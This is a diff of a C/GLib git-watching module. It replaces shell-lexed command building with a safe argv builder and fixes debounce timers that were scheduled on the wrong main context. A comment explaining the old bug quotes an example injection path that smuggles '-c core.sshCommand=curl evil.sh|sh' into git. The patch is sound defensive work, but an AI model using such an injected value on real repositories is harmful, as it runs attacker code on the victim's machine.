@@ -67,7 +67,16 @@ struct _PodGitModule
     GFileMonitor *index_monitor;        /* watches .git/index */
     GFileMonitor *packed_refs_monitor;  /* watches .git/packed-refs */
     GFileMonitor *reftable_monitor;     /* watches .git/reftable/ (reftable backend) */
-    guint         debounce_timer;  /* coalesce rapid changes */
+
+    /*
+     * The context start() was handed, kept because the debounce is
+     * scheduled from GFileMonitor::changed, which is given no context of
+     * its own. Not owned: the engine outlives its modules, and reffing
+     * it here would keep the application's context alive past the loop
+     * that runs it.
+     */
+    GMainContext *context;
+    GSource      *debounce_source;  /* coalesce rapid changes */
     gchar        *last_head;       /* last known HEAD ref */
     gchar        *last_commit;     /* last known commit hash */
     gboolean      started;
@@ -119,6 +128,65 @@ static const gchar *handler_events[] = {
 /* ------------------------------------------------------------------ */
 
 /*
+ * git_build_argv:
+ * @repo_path: path to the git repository root
+ * @args: additional arguments after "git -C <repo_path>"
+ * @error: (out) (nullable): set when @args cannot be lexed
+ *
+ * Builds the argv for one git invocation: `git`, `-C`, the repository
+ * path as exactly one word, then @args split the way a shell would
+ * split it.
+ *
+ * @repo_path is the reason this exists. It used to be interpolated into
+ * a command line as `git -C '%s' %s` and handed to
+ * g_spawn_command_line_sync(), which does not run a shell but does lex
+ * with g_shell_parse_argv() -- so the quotes were honoured and a
+ * repo_path containing one closed them. The path is a handler
+ * parameter, so it can come from an interpolated event field, and the
+ * words after the break are git's own options:
+ *
+ *   repo_path = "/tmp/r' -c core.sshCommand=curl\ evil.sh|sh '"
+ *
+ * gives git a -c it will obey on the next fetch. Shell metacharacters
+ * were never the risk here; argv words were, and quoting the path in
+ * the format string is what made them reachable.
+ *
+ * @args stays lexed, because `git->run("log --oneline -n 5")` is the
+ * documented shape of that parameter and the caller means those spaces.
+ *
+ * Returns: (transfer full) (nullable): NULL-terminated argv, or %NULL
+ */
+static gchar **
+git_build_argv(const gchar  *repo_path,
+               const gchar  *args,
+               GError      **error)
+{
+    gchar     **words = NULL;
+    gint        n_words = 0;
+    GPtrArray  *argv;
+    gint        i;
+
+    g_return_val_if_fail(repo_path != NULL, NULL);
+
+    if (args != NULL && *args != '\0' &&
+        !g_shell_parse_argv(args, &n_words, &words, error))
+        return NULL;
+
+    argv = g_ptr_array_new();
+    g_ptr_array_add(argv, g_strdup("git"));
+    g_ptr_array_add(argv, g_strdup("-C"));
+    g_ptr_array_add(argv, g_strdup(repo_path));
+
+    for (i = 0; i < n_words; i++)
+        g_ptr_array_add(argv, g_strdup(words[i]));
+
+    g_ptr_array_add(argv, NULL);
+    g_strfreev(words);
+
+    return (gchar **)g_ptr_array_free(argv, FALSE);
+}
+
+/*
  * run_git_command:
  * @repo_path: path to the git repository root
  * @args: additional arguments after "git -C <repo_path>"
@@ -130,20 +198,27 @@ static gchar *
 run_git_command(const gchar *repo_path,
                 const gchar *args)
 {
-    gchar *cmdline;
-    gchar *std_out = NULL;
-    gchar *std_err = NULL;
-    gint   exit_status = 0;
+    g_auto(GStrv) argv = NULL;
+    g_autoptr(GError) error = NULL;
+    gchar   *std_out = NULL;
+    gchar   *std_err = NULL;
+    gint     wait_status = 0;
     gboolean ok;
 
-    cmdline = g_strdup_printf("git -C '%s' %s", repo_path, args);
+    argv = git_build_argv(repo_path, args, &error);
+    if (argv == NULL)
+    {
+        g_warning("git: cannot parse arguments '%s': %s",
+                  args != NULL ? args : "",
+                  error != NULL ? error->message : "unknown error");
+        return NULL;
+    }
 
-    ok = g_spawn_command_line_sync(cmdline, &std_out, &std_err,
-                                   &exit_status, NULL);
-    g_free(cmdline);
+    ok = g_spawn_sync(NULL, argv, NULL, G_SPAWN_SEARCH_PATH, NULL, NULL,
+                      &std_out, &std_err, &wait_status, NULL);
     g_free(std_err);
 
-    if (!ok || exit_status != 0)
+    if (!ok || !g_spawn_check_wait_status(wait_status, NULL))
     {
         g_free(std_out);
         return NULL;
@@ -354,7 +429,14 @@ debounce_timer_cb(gpointer user_data)
     gchar *current_branch;
     gchar *current_commit;
 
-    self->debounce_timer = 0;
+    /*
+     * The one-shot destroys itself by returning G_SOURCE_REMOVE; this
+     * only drops the reference pod_timeout_source_attach() left us, and
+     * it is what lets schedule_debounce() see that no debounce is
+     * pending. Safe from inside the source's own callback -- the context
+     * holds its own reference for the dispatch.
+     */
+    pod_source_clear(&self->debounce_source);
     pending = self->pending_changes;
     self->pending_changes = 0;
 
@@ -443,11 +525,25 @@ schedule_debounce(PodGitModule *self,
 {
     self->pending_changes |= change_flag;
 
-    if (self->debounce_timer != 0)
+    if (self->debounce_source != NULL)
         return;
 
-    self->debounce_timer = g_timeout_add(self->poll_interval,
-                                          debounce_timer_cb, self);
+    /*
+     * The context start() stored, not the global default one
+     * g_timeout_add() would have picked.
+     *
+     * Every caller is a GFileMonitor::changed handler with no context of
+     * its own, so a stored field is the only thing there is to read.
+     * Under an embedded engine -- where start() is given the context the
+     * application pushed -- the debounce went onto a loop nobody runs,
+     * so the monitors fired, the pending flags accumulated and not one
+     * on_head_change, on_ref_update or on_index_change was ever emitted:
+     * a watcher that watched and reported nothing. The paired
+     * g_source_remove() searched that same default context, so stop()
+     * could not have cancelled it either.
+     */
+    self->debounce_source = pod_timeout_source_attach(
+        self->context, self->poll_interval, debounce_timer_cb, self);
 }
 
 /* ------------------------------------------------------------------ */
@@ -663,8 +759,6 @@ pod_git_module_start(PodEventSource  *source,
     gchar *path;
     GError *local_error = NULL;
 
-    (void)context;
-
     if (self->started)
         return TRUE;
 
@@ -674,6 +768,8 @@ pod_git_module_start(PodEventSource  *source,
                     "GitModule: no repo path specified");
         return FALSE;
     }
+
+    self->context = context;
 
     git_dir = g_build_filename(self->repo_path, ".git", NULL);
     if (!g_file_test(git_dir, G_FILE_TEST_IS_DIR))
@@ -867,11 +963,7 @@ pod_git_module_stop(PodEventSource *source)
     if (!self->started)
         return;
 
-    if (self->debounce_timer != 0)
-    {
-        g_source_remove(self->debounce_timer);
-        self->debounce_timer = 0;
-    }
+    pod_source_clear(&self->debounce_source);
 
     if (self->head_monitor != NULL)
     {
@@ -2798,7 +2890,8 @@ pod_git_module_init(PodGitModule *self)
     self->head_monitor   = NULL;
     self->refs_monitor   = NULL;
     self->index_monitor  = NULL;
-    self->debounce_timer = 0;
+    self->context        = NULL;
+    self->debounce_source = NULL;
     self->last_head      = NULL;
     self->last_commit    = NULL;
     self->started        = FALSE;
@@ -2816,6 +2909,13 @@ pod_git_module_new(const gchar *repo_path)
                         "repo-path", repo_path,
                         NULL);
 }
+
+/*
+ * Stamps this .so with the module ABI it was compiled against, so an
+ * engine loading a stale copy of it can refuse rather than register a
+ * GType whose class struct is a different shape.
+ */
+POD_MODULE_DECLARE_ABI()
 
 G_MODULE_EXPORT GType
 pod_module_register(void)
